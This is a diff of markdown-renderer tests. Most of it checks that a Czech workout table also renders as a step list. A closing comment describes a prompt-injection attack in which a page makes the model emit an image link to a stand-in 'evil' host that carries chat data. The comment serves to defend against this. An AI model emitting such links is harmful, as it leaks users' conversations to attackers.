@@ -247,6 +247,46 @@ describe('numeric table columns', () => {
   });
 });
 
+describe('a table of steps with instructions also renders as a list', () => {
+  const plan = `| Blok | Cvik | Náčiní | Objem | Pokyny |
+|---|---|---|---|---|
+| A | **Shyby** | Kruhy \`01\` | 4, 4, 3 op. | Lopatky dolů před každým opakováním, pomalý spoušť dolů |
+| B | Kliky | Vlastní | 3× 16 op. | Pevný střed, lokty 45°, poslední série do RPE 8 |`;
+
+  function render(markdown: string): HTMLElement {
+    const el = document.createElement('div');
+    el.innerHTML = renderMarkdown(markdown);
+    return el;
+  }
+
+  it('keeps the table and adds one titled step per row, labelled values and the sentences apart', () => {
+    const el = render(plan);
+    const wrapper = el.querySelector('.table-wrapper')!;
+    expect(wrapper.classList).toContain('has-steps');
+    expect(wrapper.classList).toContain('steps-compact');
+    expect(el.querySelectorAll('table tbody tr')).toHaveLength(2);
+    const steps = [...el.querySelectorAll('.table-steps > li')];
+    expect(steps.map((s) => s.querySelector('.table-step-title')?.textContent)).toEqual(['Shyby', 'Kliky']);
+    expect(steps[0]!.querySelector('.table-step-title strong')).not.toBeNull();
+    const facts = [...steps[0]!.querySelectorAll('.table-step-facts dt')].map((dt) => dt.textContent);
+    expect(facts).toEqual(['Blok', 'Náčiní', 'Objem']);
+    expect(steps[0]!.querySelector('.table-step-facts code')?.textContent).toBe('01');
+    expect(steps[1]!.querySelector('.table-step-note dt')?.textContent).toBe('Pokyny');
+    expect(steps[1]!.querySelector('.table-step-note dd')?.textContent).toContain('lokty 45°');
+  });
+
+  it('leaves an ordinary table alone', () => {
+    const el = render('| A | B | C | D |\n|---|---|---|---|\n| 1 | x | y | z |\n| 2 | x | y | z |');
+    expect(el.querySelector('.table-wrapper')!.classList).not.toContain('has-steps');
+    expect(el.querySelector('.table-steps')).toBeNull();
+  });
+
+  it('escapes the labels it repeats', () => {
+    const el = render(plan.replace('| Blok |', '| <b>Blok</b> |'));
+    expect(el.querySelector('.table-step-facts dt b')).toBeNull();
+  });
+});
+
 describe('external images never load by themselves', () => {
   // A prompt-injected page can make the model emit ![](https://evil/?d=<chat data>):
   // an <img> would send that request the moment the reply renders
